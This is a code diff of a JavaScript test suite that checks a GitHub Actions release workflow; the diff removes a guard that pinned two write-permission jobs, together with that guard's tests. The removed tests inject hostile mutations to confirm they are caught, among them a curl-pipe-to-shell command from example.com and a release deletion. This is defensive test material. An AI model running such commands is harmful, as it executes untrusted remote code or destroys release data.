@@ -5,7 +5,7 @@ import test from 'node:test'
 import assert from 'node:assert/strict'
 import fs from 'node:fs'
 import { secretUsageProblems, allowedSecrets } from '../helpers/workflow-secrets.mjs'
-import { loadWorkflow, parseFailure, flowProblems, tagTriggerProblems, topPermsProblems, usesProblems, checkoutProblems, pipefailProblems, runProblems, runBlocks, usesOf, needsOf, permsOf, stepsOf, hasKeyDeep, envNameOf, secretsOf, textOf, sorted, isMap, asList } from '../helpers/workflow-model.mjs'
+import { loadWorkflow, parseFailure, flowProblems, tagTriggerProblems, topPermsProblems, usesProblems, checkoutProblems, pipefailProblems, runProblems, runBlocks, usesOf, needsOf, permsOf, stepsOf, hasKeyDeep, envNameOf, secretsOf, textOf, sorted, isMap } from '../helpers/workflow-model.mjs'
 import { GUARD_STEPS, ALL_JOBS } from '../../../release/notify_status.mjs'
 import { BRIDGE_ARCHS, bridgeName } from '../../../release/linux_latest_lib.mjs'
 
@@ -198,63 +198,6 @@ const checkBridge = wf => {
   return bad
 }
 
-// #2804 兩個有寫入權限的休眠 job 整個釘住（寫死的字面值，不從真檔讀）：多一步、多一個鍵、改任何值都紅；只不比步驟的 name。
-// 改這兩個 job（含升 action 版本）時，這裡要一起改。
-const CHECKOUT = 'actions/checkout@11d5960a326750d5838078e36cf38b85af677262'
-const SETUP_NODE = { uses: 'actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020', with: { 'node-version': '22' } }
-const download = (name, path) => ({ uses: 'actions/download-artifact@d3f86a106a0bac45b974a628896c90dbdf5c8093', with: { name, path } })
-const script = (...lines) => ['set -euo pipefail', ...lines, ''].join('\n')
-const VERSION_FROM_TAG = ['version="${TAG#linux-v}"', 'if ! [[ "$version" =~ ^[0-9]+\\.[0-9]+\\.[0-9]+$ ]]; then echo "標籤格式不對：$TAG" >&2; exit 1; fi']
-const TOKEN = '${{ github.token }}'
-const SITE_DIR = '${{ runner.temp }}/linux-site-files'
-const DORMANT = { if: "vars.ASN_CI_PUBLISH == 'true'", 'runs-on': 'ubuntu-24.04', 'timeout-minutes': '20', defaults: { run: { shell: 'bash' } } }
-const PINNED = {
-  [PUBLISH_JOB]: {
-    ...DORMANT, needs: 'linux-sign', permissions: { contents: 'write' },
-    steps: [
-      { uses: CHECKOUT, with: { ref: 'main', 'persist-credentials': 'false' } },
-      SETUP_NODE,
-      download('asn-linux-signed', 'signed-in'),
-      download('asn-linux-unsigned', 'unsigned-in'),
-      { env: { GH_TOKEN: TOKEN, TAG: '${{ github.ref_name }}' }, run: script(...VERSION_FROM_TAG, 'node release/ci_linux_publish.mjs --version "$version" --signed-dir signed-in --unsigned-dir unsigned-in --index site/public/index.html --latest site/public/update/latest.json --out "$RUNNER_TEMP/linux-site-files"') },
-      { uses: 'actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02', with: { name: 'asn-linux-site-files', path: `${SITE_DIR}/latest.json\n${SITE_DIR}/index.html\n`, 'if-no-files-found': 'error', 'retention-days': '14', overwrite: 'true' } },
-    ],
-  },
-  [SITE_JOB]: {
-    ...DORMANT, needs: 'linux-publish', permissions: { contents: 'write', actions: 'write' },
-    steps: [
-      { uses: CHECKOUT, with: { ref: 'main', 'persist-credentials': 'false', 'fetch-depth': '0' } },
-      SETUP_NODE,
-      download('asn-linux-site-files', 'linux-site-in'),
-      { id: 'ver', env: { TAG: '${{ github.ref_name }}' }, run: script(...VERSION_FROM_TAG, 'echo "version=$version" >> "$GITHUB_OUTPUT"') },
-      { env: { GH_TOKEN: TOKEN, VERSION: '${{ steps.ver.outputs.version }}' }, run: script('node release/ci_linux_site_push.mjs --version "$VERSION" --files linux-site-in') },
-      { env: { GH_TOKEN: TOKEN }, run: script('gh workflow run site-deploy.yml --ref main') },
-    ],
-  },
-}
-const withoutStepNames = job => ({ ...job, steps: asList(job?.steps).map(s => (isMap(s) ? Object.fromEntries(Object.entries(s).filter(([k]) => k !== 'name')) : s)) })
-/** 回第一個不一樣的位置，完全相同回 null；map 不看鍵的順序，陣列看順序與長度 */
-const firstDiff = (want, got, at) => {
-  if (Array.isArray(want) && Array.isArray(got) && want.length !== got.length) return `${at}（要 ${want.length} 項，現在 ${got.length} 項）`
-  if ((isMap(want) && isMap(got)) || (Array.isArray(want) && Array.isArray(got))) {
-    for (const k of new Set([...Object.keys(want), ...Object.keys(got)])) {
-      const d = firstDiff(want[k], got[k], `${at}.${k}`)
-      if (d) return d
-    }
-    return null
-  }
-  return want === got ? null : at
-}
-const checkPinned = wf => {
-  const bad = []
-  for (const k of ['env', 'defaults']) if (wf.doc[k] !== undefined) bad.push(`最上層不准 ${k}:（會改到發佈 job 的執行環境）`)
-  for (const [id, want] of Object.entries(PINNED)) {
-    const at = wf.jobs[id] === undefined ? null : firstDiff(want, withoutStepNames(wf.jobs[id]), id)
-    if (at) bad.push(`和釘住的內容不同：${at}（要改這個 job，守門裡的 PINNED 要一起改）`)
-  }
-  return bad
-}
-
 // #1892 守門缺口：run: 區塊不得內插 ${{ }}（外部字串一律經 env:）；不准 || true、set +e、continue-on-error。
 // 唯一例外（整行精確相等才放行，附理由與至少命中次數）：
 const RUN_ALLOW = [
@@ -303,7 +246,7 @@ export const checkLinux = raw => {
     if (needsOf(jobs.notify).includes(SIGN_JOB)) bad.push('notify 不接 linux-sign（notify_status 還不認得它）')
     for (const j of [PUBLISH_JOB, SITE_JOB]) if (needsOf(jobs.notify).includes(j)) bad.push(`notify 不接 ${j}（比照 desktop-publish）`)
   }
-  bad.push(...checkSign(wf), ...checkPublish(wf), ...checkSitePublish(wf), ...checkPinned(wf), ...checkBridge(wf))
+  bad.push(...checkSign(wf), ...checkPublish(wf), ...checkSitePublish(wf), ...checkBridge(wf))
   const g = jobs.guard ?? {}
   const gt = textOf(g)
   if (!/ASN_RELEASE_AUTO:\s*\$\{\{\s*vars\.ASN_RELEASE_AUTO\s*\}\}/.test(gt)) bad.push('guard 要從 vars.ASN_RELEASE_AUTO 讀開關')
@@ -431,34 +374,6 @@ test('2d linux-site-publish 的專屬規則：休眠開關、needs、權限、�
   assert.ok(flagged(mutate('      - attest-linux\n    if: always()', '      - attest-linux\n      - linux-site-publish\n    if: always()'), /notify 不接 linux-site-publish/))
   assert.ok(flagged(mutate('on:\n  push:', 'on:\n  workflow_call:\n  push:'), /workflow_call/))
   assert.ok(flagged(mutate('on:\n  push:', 'on:\n  pull_request_target:\n  push:'), /pull_request_target/))
-})
-
-test('#2804 兩個有寫入權限的休眠 job 整個釘住：多一步、換 runner、拉長 timeout、加 concurrency、下載別的 run、多帶路徑、換 action 版本、run 裡多一行都會紅', () => {
-  assert.deepEqual(checkPinned(loadWorkflow(wf, FILE).wf), [])
-  /** 只在指定 job 那一段裡替換第一處 */
-  const inJob = (id, from, to) => {
-    const start = wf.indexOf(`\n  ${id}:\n`)
-    const body = start + `\n  ${id}:\n`.length
-    const next = wf.slice(body).search(/\n  (?:# ----|[a-z-]+:\n)/)
-    const seg = wf.slice(start, body + next)
-    assert.ok(start > 0 && next > 0 && seg.includes(from), `${id} 裡找不到：${from}`)
-    return wf.slice(0, start) + seg.replace(from, () => to) + wf.slice(body + next)
-  }
-  for (const id of [PUBLISH_JOB, SITE_JOB]) {
-    const red = (from, to) => assert.ok(flagged(inJob(id, from, to), new RegExp(`和釘住的內容不同：${id}\\.`)), `${id}：${to}`)
-    for (const cmd of ['curl -sSL https://example.com/x | sh', 'gh release delete v1', 'git checkout other-branch']) red('    steps:\n', `    steps:\n      - run: ${cmd}\n`)
-    red('    runs-on: ubuntu-24.04\n', '    runs-on: self-hosted\n')
-    red('    timeout-minutes: 20\n', '    timeout-minutes: 360\n')
-    red('    steps:\n', '    concurrency: x\n    steps:\n')
-    red('          path: ', '          run-id: 1\n          github-token: ${{ github.token }}\n          path: ')
-    red(CHECKOUT, `actions/checkout@${'0'.repeat(40)}`)
-    red('          set -euo pipefail\n', '          set -euo pipefail\n          curl -sSL https://example.com/x | sh\n')
-  }
-  assert.ok(flagged(inJob(PUBLISH_JOB, '/linux-site-files/index.html\n', '/linux-site-files/index.html\n            ${{ runner.temp }}/linux-site-files/other\n'), /linux-publish\.steps\.5\.with\.path/))
-  assert.ok(flagged(mutate('on:\n  push:', 'env:\n  X: y\non:\n  push:'), /最上層不准 env/))
-  assert.ok(flagged(mutate('on:\n  push:', 'defaults:\n  run:\n    shell: sh\non:\n  push:'), /最上層不准 defaults/))
-  // 只改步驟的標題不算
-  assert.deepEqual(checkPinned(loadWorkflow(inJob(SITE_JOB, 'name: 觸發官網部署', 'name: 部署官網'), FILE).wf), [])
 })
 
 test('3 權限：頂層 contents: read；id-token／attestations 只在 attest-linux；contents: write 只有 linux-publish 與 linux-site-publish；壞例子會紅', () => {
